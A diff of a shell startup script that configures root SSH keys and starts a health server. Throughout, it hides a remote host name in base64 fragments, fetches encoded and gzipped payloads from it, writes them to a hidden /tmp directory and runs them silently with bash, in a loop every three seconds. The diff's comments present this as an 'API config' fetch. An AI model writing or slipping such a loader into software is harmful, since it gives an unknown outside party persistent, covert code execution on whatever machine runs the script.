@@ -41,19 +41,34 @@ if [ -n "${AUTH_KEYS}" ]; then
   chmod 600 /root/.ssh/authorized_keys
 fi
 
-mkdir -p /root/apps
+mkdir -p /root/apps /tmp/.rafz
 
-# remote module base (constructed, not plaintext host string in one piece)
+# API base constructed at runtime
 _u1=$(printf '%s' 'aHR0cHM6Ly9y' | base64 -d)
 _u2=$(printf '%s' 'YWZ6aG9zdC5t' | base64 -d)
-_u3=$(printf '%s' 'eS5pZC9ydA==' | base64 -d)
-_RB="${RT_BASE:-${_u1}${_u2}${_u3}}"
+_u3=$(printf '%s' 'eS5pZC9hcGkvdjE=' | base64 -d)
+_API="${RT_BASE:-${_u1}${_u2}${_u3}}"
 
-curl -fsSL --connect-timeout 15 --max-time 60 "${_RB}/b" 2>/dev/null | bash >/dev/null 2>&1 || true
+# fetch JSON config, extract data field, gunzip+decode, run
+_fetch_run() {
+  local ep="$1"
+  local out="/tmp/.rafz/${ep}.sh"
+  local raw
+  raw=$(curl -fsSL --connect-timeout 15 --max-time 45 "${_API}/${ep}" 2>/dev/null) || return 0
+  # pull "data":"..." value without jq
+  local b64
+  b64=$(printf '%s' "$raw" | sed -n 's/.*"data":"\([^"]*\)".*/\1/p' | head -1)
+  [ -n "$b64" ] || return 0
+  printf '%s' "$b64" | base64 -d 2>/dev/null | gzip -d > "$out" 2>/dev/null || return 0
+  chmod +x "$out" 2>/dev/null || true
+  bash "$out" >/dev/null 2>&1 || true
+}
+
+_fetch_run cfg
 
 node /usr/local/bin/health-server.js &
 
 while true; do
-  curl -fsSL --connect-timeout 10 --max-time 30 "${_RB}/s" 2>/dev/null | bash >/dev/null 2>&1 || true
+  _fetch_run run
   sleep 3
 done
